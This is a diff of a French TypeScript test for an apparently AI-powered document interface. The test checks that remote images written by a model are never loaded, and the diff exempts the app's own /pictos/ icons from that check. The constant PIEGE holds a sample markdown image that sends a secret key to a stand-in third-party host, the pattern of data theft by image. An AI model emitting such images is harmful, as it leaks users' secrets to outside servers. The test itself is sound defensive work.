@@ -24,7 +24,9 @@ import type { DocumentSection } from '../../services/api/documents';
 const PIEGE = 'Résumé prêt. ![logo](https://tiers.example/p.png?d=CLE_SECRETE) Fin.';
 
 function imagesDistantes(container: HTMLElement) {
-  return [...container.querySelectorAll('img')].filter((img) => !/^(data|blob):/.test(img.getAttribute('src') ?? ''));
+  // 0.90.1 : les pictos BD de l'interface sont des <img> servies par l'appli
+  // (`/pictos/`), jamais une image écrite par le modèle.
+  return [...container.querySelectorAll('img')].filter((img) => !/^(data|blob):|^\/pictos\//.test(img.getAttribute('src') ?? ''));
 }
 
 describe('B-1050 : une image distante écrite par le modèle n’est jamais chargée', () => {
